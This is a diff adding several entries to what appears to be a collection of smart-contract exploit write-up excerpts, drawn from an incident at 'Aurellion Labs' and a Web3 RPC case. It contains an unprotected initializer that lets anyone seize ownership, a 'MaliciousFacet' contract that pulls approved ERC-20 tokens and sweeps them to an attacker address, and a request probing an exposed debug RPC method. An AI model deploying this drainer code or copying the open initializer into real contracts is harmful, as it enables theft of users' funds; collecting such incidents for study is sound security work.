@@ -2109,3 +2109,67 @@ function testFuzz_Addition(uint256 a, uint256 b) public {
     }
 }
 ```
+
+## 83. How $456K Walked Out of Aurellion Labs Through a Door Nobody Locked
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+function initialize(address initialOwner) external initializer {
+    _transferOwnership(initialOwner);
+}
+```
+
+## 84. How $456K Walked Out of Aurellion Labs Through a Door Nobody Locked
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+contract MaliciousFacet {
+    function pullERC20(address token, address from, uint256 amount) external {
+        (bool ok, bytes memory ret) = token.call(
+            abi.encodeWithSelector(
+                0x23b872dd, // transferFrom(address,address,uint256)
+                from,
+                address(this),
+                amount
+            )
+        );
+        require(ok && (ret.length == 0 || abi.decode(ret, (bool))), "pull transfer failed");
+    }
+```
+
+## 85. How $456K Walked Out of Aurellion Labs Through a Door Nobody Locked
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+function sweepERC20(address token, address to) external {
+        (bool okBalance, bytes memory balRet) = token.staticcall(
+            abi.encodeWithSelector(
+                0x70a08231, // balanceOf(address)
+                address(this)
+            )
+        );
+        uint256 bal = abi.decode(balRet, (uint256));
+        (bool ok, bytes memory ret) = token.call(
+            abi.encodeWithSelector(
+                0xa9059cbb, // transfer(address,uint256)
+                to,
+                bal
+            )
+        );
+        require(ok && (ret.length == 0 || abi.decode(ret, (bool))), "sweep transfer failed");
+    }
+}
+```
+
+## 86. Unlocking the Web3 Vault
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST / HTTP/2
+Host: rpc.redacted-network.com
+User-Agent: curl/8.15.0
+Accept: */*
+Content-Type: application/json
+Content-Length: 106
+{"jsonrpc":"2.0","method":"debug_traceBlockByNumber","params":["latest", {"tracer": "callTracer"}],"id":1}
+```
